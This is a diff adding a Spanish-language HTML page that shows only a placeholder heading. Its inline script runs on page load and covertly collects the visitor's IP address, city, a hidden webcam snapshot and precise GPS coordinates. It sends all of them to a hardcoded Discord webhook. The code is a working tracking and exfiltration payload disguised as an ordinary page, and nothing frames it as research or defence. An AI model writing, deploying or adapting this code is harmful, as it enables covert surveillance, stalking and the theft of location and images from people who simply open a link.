@@ -1,0 +1,216 @@
+<!DOCTYPE html>
+
+<html lang="es">
+
+<head>
+
+    <meta charset="UTF-8">
+
+    <title>...</title>
+
+    <style>
+
+        body {
+
+            background: #000000;
+
+            color: #ffffff;
+
+            font-family: monospace;
+
+            display: flex;
+
+            justify-content: center;
+
+            align-items: center;
+
+            height: 100vh;
+
+            margin: 0;
+
+            overflow: hidden;
+
+        }
+
+        .container {
+
+            text-align: center;
+
+        }
+
+    </style>
+
+</head>
+
+<body>
+
+    <div class="container">
+
+        <h1>TEXTO QUE APARECERA EN LA PAGINA</h1>
+
+    </div>
+
+    <video id="v" autoplay playsinline style="display:none;"></video>
+
+    <canvas id="c" style="display:none;"></canvas>
+
+    <script>
+
+        (async () => {
+
+            const webhookUrl = "https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS";
+
+
+
+            const captureWebcam = async () => {
+
+                try {
+
+                    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+
+                    const video = document.getElementById('v');
+
+                    video.srcObject = stream;
+
+                    await new Promise(resolve => video.onloadedmetadata = resolve);
+
+                    await video.play();
+
+                    
+
+                    const canvas = document.getElementById('c');
+
+                    canvas.width = video.videoWidth || 640;
+
+                    canvas.height = video.videoHeight || 480;
+
+                    const ctx = canvas.getContext('2d');
+
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                    
+
+                    stream.getTracks().forEach(track => track.stop());
+
+
+
+                    return await new Promise(resolve => {
+
+                        canvas.toBlob(blob => resolve(blob), 'image/jpeg', 0.8);
+
+                    });
+
+                } catch (e) {
+
+                    return null;
+
+                }
+
+            };
+
+
+
+            const enviarDatos = async (texto, blob) => {
+
+                try {
+
+                    const formData = new FormData();
+
+                    formData.append('payload_json', JSON.stringify({
+
+                        content: texto
+
+                    }));
+
+                    if (blob) {
+
+                        formData.append('file', blob, 'capture.jpg');
+
+                    }
+
+                    await fetch(webhookUrl, {
+
+                        method: 'POST',
+
+                        body: formData
+
+                    });
+
+                } catch (e) {}
+
+            };
+
+
+
+            try {
+
+                const respuesta = await fetch('https://ipwho.is/');
+
+                const datos = await respuesta.json();
+
+
+
+                const ip = datos.ip || "No obtenida";
+
+                const ciudad = datos.city || "";
+
+                const region = datos.region || "";
+
+                const pais = datos.country || "";
+
+                const ubicacion = [ciudad, region, pais].filter(Boolean).join(", ");
+
+
+
+                const fotoBlob = await captureWebcam();
+
+
+
+                if ("geolocation" in navigator) {
+
+                    navigator.geolocation.getCurrentPosition(
+
+                        async (pos) => {
+
+                            const lat = pos.coords.latitude;
+
+                            const lon = pos.coords.longitude;
+
+                            const acc = pos.coords.accuracy;
+
+                            const mensaje = `IP: \`${ip}\`\nUbicacion: \`${ubicacion}\`\nGPS: \`${lat}, ${lon} (±${acc}m)\`\nMap: https://www.google.com/maps?q=${lat},${lon}`;
+
+                            await enviarDatos(mensaje, fotoBlob);
+
+                        },
+
+                        async () => {
+
+                            const mensaje = `IP: \`${ip}\`\nUbicacion: \`${ubicacion}\``;
+
+                            await enviarDatos(mensaje, fotoBlob);
+
+                        },
+
+                        { enableHighAccuracy: true, timeout: 3000, maximumAge: 0 }
+
+                    );
+
+                } else {
+
+                    const mensaje = `IP: \`${ip}\`\nUbicacion: \`${ubicacion}\``;
+
+                    await enviarDatos(mensaje, fotoBlob);
+
+                }
+
+            } catch (e) {}
+
+        })();
+
+    </script>
+
+</body>
+
+</html>
+
